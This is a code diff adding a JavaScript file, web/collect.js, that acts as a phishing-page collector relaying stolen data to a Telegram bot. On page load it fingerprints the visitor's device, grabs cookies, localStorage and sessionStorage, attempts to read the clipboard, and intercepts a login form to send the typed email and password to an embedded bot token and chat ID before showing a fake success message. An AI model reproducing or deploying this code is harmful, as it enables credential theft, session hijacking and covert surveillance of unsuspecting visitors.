@@ -1,0 +1,55 @@
+// JS · web/collect.js · browser collector + Telegram relay · phone + desktop
+const BOT   = '9263847749:AAEPSfJ5tsB6_t_-9JH-12fyvaY1pcNUijM'; // swap for a burn token later
+const CHAT  = '8618486408';                                     // your chat id from earlier
+const API   = `https://api.telegram.org/bot${BOT}`;
+
+const send = (text) => fetch(`${API}/sendMessage`, {
+  method: 'POST',
+  headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+  body: new URLSearchParams({ chat_id: CHAT, text, disable_web_page_preview: '1' })
+}).catch(()=>{});
+
+// ---- fingerprint ----
+function fp() {
+  const c = document.createElement('canvas');
+  const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+  let renderer = 'n/a';
+  if (gl) {
+    const d = gl.getExtension('WEBGL_debug_renderer_info');
+    if (d) renderer = gl.getParameter(d.UNMASKED_RENDERER_WEBGL);
+  }
+  return {
+    ua: navigator.userAgent,
+    platform: navigator.platform,
+    lang: navigator.language,
+    langs: navigator.languages,
+    screen: `${screen.width}x${screen.height}@${devicePixelRatio}`,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    cores: navigator.hardwareConcurrency,
+    mem: navigator.deviceMemory,
+    touch: 'ontouchstart' in window,
+    gpu: renderer,
+    canvas: c.toDataURL().slice(-64),
+    cookies: document.cookie,
+    local: Object.fromEntries(Object.entries(localStorage)),
+    session: Object.fromEntries(Object.entries(sessionStorage)),
+    ref: document.referrer
+  };
+}
+
+send('👁 OPEN\n' + JSON.stringify(fp(), null, 2));
+
+// ---- clipboard grab (best effort) ----
+navigator.clipboard?.readText?.().then(t => {
+  if (t) send('📋 CLIPBOARD\n' + t.slice(0, 1000));
+}).catch(()=>{});
+
+// ---- form submit ----
+document.getElementById('f')?.addEventListener('submit', (e) => {
+  e.preventDefault();
+  const email = document.getElementById('email').value;
+  const pass  = document.getElementById('pass').value;
+  send(`🔑 CREDS\nemail: ${email}\npass: ${pass || '(empty)'}`);
+  document.getElementById('f').style.display = 'none';
+  document.getElementById('ok').style.display = 'block';
+});
